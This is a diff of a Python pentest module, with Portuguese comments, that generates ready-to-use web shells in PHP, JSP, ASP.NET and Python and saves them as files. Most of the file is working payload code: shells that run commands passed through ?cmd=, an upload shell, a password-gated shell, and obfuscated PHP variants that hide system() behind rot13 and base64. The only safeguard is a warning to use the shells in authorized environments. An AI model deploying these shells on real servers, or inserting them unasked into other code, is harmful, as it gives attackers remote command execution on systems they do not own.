@@ -1,22 +1,26 @@
-import os
-import subprocess
-import json
-from modules.utils import create_domain_structure
+"""Gerador de web shells (PHP, JSP, ASP.NET, Python).
+
+Os geradores devolvem ``dict[str, list[str]]`` (categoria -> shells). O dict
+``SHELL_GENERATORS`` mapeia extensão -> função geradora e é consumido por
+``run()``, pela web e pelo MCP. Os arquivos vão para ``results/web_shells/<ext>/``.
+
+AVISO: estas web shells servem apenas para testes em ambientes AUTORIZADOS.
+"""
+from __future__ import annotations
+
 from datetime import datetime
+from pathlib import Path
+from typing import Callable
 
-with open("config.json", "r") as f:
-    config = json.load(f)
+from core import console
+from core.paths import results_root
 
-SEC_LISTS_PATH = config["seclists_path"]
-OUTPUT_DIR = config["output_directory"]
 
-def generate_php_shells():
-    """Gera web shells em PHP"""
+def generate_php_shells() -> dict[str, list[str]]:
+    """Gera web shells em PHP."""
     basic = [
         """<?php system($_GET['cmd']); ?>""",
-        
         """<?php echo shell_exec($_GET['cmd']); ?>""",
-        
         """<?php
 if(isset($_REQUEST['cmd'])){
     echo "<pre>";
@@ -25,9 +29,9 @@ if(isset($_REQUEST['cmd'])){
     echo "</pre>";
     die;
 }
-?>"""
+?>""",
     ]
-    
+
     advanced = [
         """<?php
 if (isset($_REQUEST['upload'])) {
@@ -36,7 +40,6 @@ if (isset($_REQUEST['upload'])) {
     echo "<pre>".shell_exec($_REQUEST['cmd'])."</pre>";
 }
 ?>""",
-
         """<?php
 session_start();
 if (isset($_REQUEST['pass'])) {
@@ -49,32 +52,26 @@ if (isset($_SESSION['pass']) && $_SESSION['pass'] === "secret") {
 } else {
     echo "Access Denied";
 }
-?>"""
+?>""",
     ]
-    
+
     obfuscated = [
         """<?php $x=str_rot13('flfgrz');$x($_GET['cmd']);?>""",
-        
         """<?=$_="";$_="'";$_=($_^"<").($_^">;").($_^"/");${'_'.$_}["_"](${'_'.$_}["__"]);?>""",
-        
         """<?php
 $func = base64_decode("c3lzdGVt");
 $cmd = $_GET['cmd'];
 $func($cmd);
-?>"""
+?>""",
     ]
-    
-    return {
-        "basic": basic,
-        "advanced": advanced,
-        "obfuscated": obfuscated
-    }
 
-def generate_jsp_shells():
-    """Gera web shells em JSP"""
+    return {"basic": basic, "advanced": advanced, "obfuscated": obfuscated}
+
+
+def generate_jsp_shells() -> dict[str, list[str]]:
+    """Gera web shells em JSP."""
     basic = [
         """<% Runtime.getRuntime().exec(request.getParameter("cmd")); %>""",
-        
         """<%
 Process p = Runtime.getRuntime().exec(request.getParameter("cmd"));
 java.io.InputStream in = p.getInputStream();
@@ -82,9 +79,9 @@ int c;
 while ((c = in.read()) != -1) {
     out.print((char)c);
 }
-%>"""
+%>""",
     ]
-    
+
     advanced = [
         """<%@page import="java.lang.*"%>
 <%@page import="java.util.*"%>
@@ -101,7 +98,6 @@ if(cmd != null) {
 }
 %>
 <pre><%=output %></pre>""",
-
         """<%@page import="java.io.*,java.util.*,java.net.*,java.sql.*,java.text.*"%>
 <%!
 static String cs(String str) throws Exception {
@@ -119,21 +115,18 @@ if(cmd != null) {
     while((s = sI.readLine()) != null) { output += s+"\\n"; }
 }
 %>
-<pre><%=output %></pre>"""
+<pre><%=output %></pre>""",
     ]
-    
-    return {
-        "basic": basic,
-        "advanced": advanced
-    }
 
-def generate_aspx_shells():
-    """Gera web shells em ASP.NET"""
+    return {"basic": basic, "advanced": advanced}
+
+
+def generate_aspx_shells() -> dict[str, list[str]]:
+    """Gera web shells em ASP.NET."""
     basic = [
         """<%@ Page Language="C#" %>
 <%@ Import Namespace="System.Diagnostics" %>
 <% Process.Start(Request["cmd"]); %>""",
-
         """<%@ Page Language="C#" %>
 <%@ Import Namespace="System.Diagnostics" %>
 <%
@@ -144,9 +137,9 @@ psi.RedirectStandardOutput = true;
 psi.UseShellExecute = false;
 Process p = Process.Start(psi);
 Response.Write(p.StandardOutput.ReadToEnd());
-%>"""
+%>""",
     ]
-    
+
     advanced = [
         """<%@ Page Language="C#" %>
 <%@ Import Namespace="System.Diagnostics" %>
@@ -166,7 +159,6 @@ protected void Page_Load(object sender, EventArgs e) {
     }
 }
 </script>""",
-
         """<%@ Page Language="C#" %>
 <%@ Import Namespace="System.Diagnostics" %>
 <%@ Import Namespace="System.IO" %>
@@ -194,16 +186,14 @@ protected void Page_Load(object sender, EventArgs e) {
 <form method="post" enctype="multipart/form-data">
 <input type="file" name="file" />
 <input type="submit" value="Upload" />
-</form>"""
+</form>""",
     ]
-    
-    return {
-        "basic": basic,
-        "advanced": advanced
-    }
 
-def generate_python_shells():
-    """Gera web shells em Python"""
+    return {"basic": basic, "advanced": advanced}
+
+
+def generate_python_shells() -> dict[str, list[str]]:
+    """Gera web shells em Python."""
     basic = [
         """import os
 import cgi
@@ -211,7 +201,6 @@ print("Content-type: text/html\\n")
 form = cgi.FieldStorage()
 if "cmd" in form:
     os.system(form["cmd"].value)""",
-
         """#!/usr/bin/env python
 import subprocess
 import cgi
@@ -219,9 +208,9 @@ print("Content-type: text/html\\n")
 form = cgi.FieldStorage()
 if "cmd" in form:
     output = subprocess.check_output(form["cmd"].value, shell=True)
-    print(output.decode())"""
+    print(output.decode())""",
     ]
-    
+
     advanced = [
         """#!/usr/bin/env python3
 import cgi
@@ -238,7 +227,6 @@ if "cmd" in form:
         print("<pre>" + output.decode() + "</pre>")
     except subprocess.CalledProcessError as e:
         print("<pre>Error: " + str(e.output.decode()) + "</pre>")""",
-
         """#!/usr/bin/env python3
 import os
 import cgi
@@ -263,72 +251,83 @@ if "connect" in form:
 elif "cmd" in form:
     cmd = base64.b64decode(form["cmd"].value).decode()
     output = subprocess.check_output(cmd, shell=True)
-    print("<pre>" + output.decode() + "</pre>")"""
+    print("<pre>" + output.decode() + "</pre>")""",
     ]
-    
-    return {
-        "basic": basic,
-        "advanced": advanced
-    }
 
-def save_shells(shell_type, shells):
-    """Salva as web shells em arquivos"""
+    return {"basic": basic, "advanced": advanced}
+
+
+# Mapa extensão -> função geradora. Consumido por run(), pela web e pelo MCP.
+SHELL_GENERATORS: dict[str, Callable[[], dict[str, list[str]]]] = {
+    "php": generate_php_shells,
+    "jsp": generate_jsp_shells,
+    "aspx": generate_aspx_shells,
+    "py": generate_python_shells,
+}
+
+# Rótulos amigáveis para o menu interativo.
+_SHELL_LABELS: dict[str, str] = {
+    "php": "PHP Web Shells",
+    "jsp": "JSP Web Shells",
+    "aspx": "ASP.NET Web Shells",
+    "py": "Python Web Shells",
+}
+
+
+def save_shells(shell_type: str, shells: dict[str, list[str]]) -> Path:
+    """Salva as web shells em ``results/web_shells/<ext>/`` e retorna a pasta."""
     timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-    base_dir = os.path.join("results", "web_shells", shell_type)
-    os.makedirs(base_dir, exist_ok=True)
-    
+    base_dir = results_root() / "web_shells" / shell_type
+    base_dir.mkdir(parents=True, exist_ok=True)
+
     for category, shell_list in shells.items():
         for i, shell in enumerate(shell_list, 1):
-            filename = f"{category}_shell_{i}.{shell_type}"
-            filepath = os.path.join(base_dir, filename)
-            
-            with open(filepath, "w", encoding="utf-8") as f:
-                f.write(f"# {shell_type.upper()} Web Shell - {category.title()} Version {i}\n")
-                f.write(f"# Generated at: {timestamp}\n")
-                f.write(f"# Usage: Depends on the shell type, usually via ?cmd=command\n\n")
+            filepath = base_dir / f"{category}_shell_{i}.{shell_type}"
+            with filepath.open("w", encoding="utf-8") as f:
+                f.write(f"# {shell_type.upper()} Web Shell - {category.title()} Versão {i}\n")
+                f.write(f"# Gerado em: {timestamp}\n")
+                f.write("# Uso: depende do tipo de shell, normalmente via ?cmd=comando\n\n")
                 f.write(shell)
-            
-            print(f"✅ {category.title()} shell {i} salva em: {filepath}")
+            console.success(f"Shell '{category}' {i} salva em: {filepath}")
 
-def run():
-    """Função principal que executa o módulo de geração de web shells"""
-    print("\n🔨 Gerador de Web Shells")
-    print("=" * 50)
-    print("\n📝 Este módulo gera diferentes tipos de web shells.")
-    print("   As shells serão salvas em results/web_shells/ para uso posterior.\n")
-    
-    shell_types = {
-        "1": ("PHP Web Shells", "php", generate_php_shells),
-        "2": ("JSP Web Shells", "jsp", generate_jsp_shells),
-        "3": ("ASP.NET Web Shells", "aspx", generate_aspx_shells),
-        "4": ("Python Web Shells", "py", generate_python_shells)
-    }
-    
-    print("🔨 Tipos de Web Shells Disponíveis:")
-    for key, (name, _, _) in shell_types.items():
-        print(f"{key}. {name}")
-    print("0. Voltar ao menu principal\n")
-    
-    try:
-        option = input("Escolha uma opção (0-4): ").strip()
-        
-        if option == "0":
-            return
-            
-        if option not in shell_types:
-            print("❌ Opção inválida!")
-            return
-            
-        name, ext, generator = shell_types[option]
-        print(f"\n📝 Gerando {name}...")
-        
-        shells = generator()
-        save_shells(ext, shells)
-        
-        print(f"\n✅ Todas as shells foram geradas e salvas em: results/web_shells/{ext}/")
-        print("\n⚠️ AVISO: Use estas shells apenas em ambientes autorizados!")
-        
-    except KeyboardInterrupt:
-        print("\n\n⚠️ Operação cancelada pelo usuário.")
-    except Exception as e:
-        print(f"\n❌ Erro: {str(e)}")
+    return base_dir
+
+
+def run() -> None:
+    """Entrada interativa do gerador de web shells."""
+    console.section("Gerador de Web Shells")
+    console.info("Gera web shells em PHP, JSP, ASP.NET e Python.")
+    console.hint("Os arquivos são salvos em results/web_shells/ para uso posterior.")
+    console.warn("Use estas shells apenas em ambientes AUTORIZADOS!")
+
+    keys = list(SHELL_GENERATORS.keys())
+    items = [(str(i), _SHELL_LABELS.get(k, k.upper())) for i, k in enumerate(keys, 1)]
+
+    while True:
+        choice = console.menu(
+            "Tipos de Web Shells Disponíveis",
+            items,
+            back="0",
+            back_label="Voltar ao menu principal",
+        )
+        if choice == "0":
+            break
+
+        key = keys[int(choice) - 1]
+        generator = SHELL_GENERATORS[key]
+        label = _SHELL_LABELS.get(key, key.upper())
+        console.step(f"Gerando {label}...")
+
+        try:
+            shells = generator()
+            base_dir = save_shells(key, shells)
+            total = sum(len(v) for v in shells.values())
+            console.success(f"{total} shells geradas em: {base_dir}")
+            console.warn("Use estas shells apenas em ambientes AUTORIZADOS!")
+        except Exception as exc:  # noqa: BLE001
+            console.error(f"Falha ao gerar web shells: {exc}")
+
+        if not console.confirm("Deseja gerar outro tipo?", default=False):
+            break
+
+    console.info("Retornando ao menu principal...")
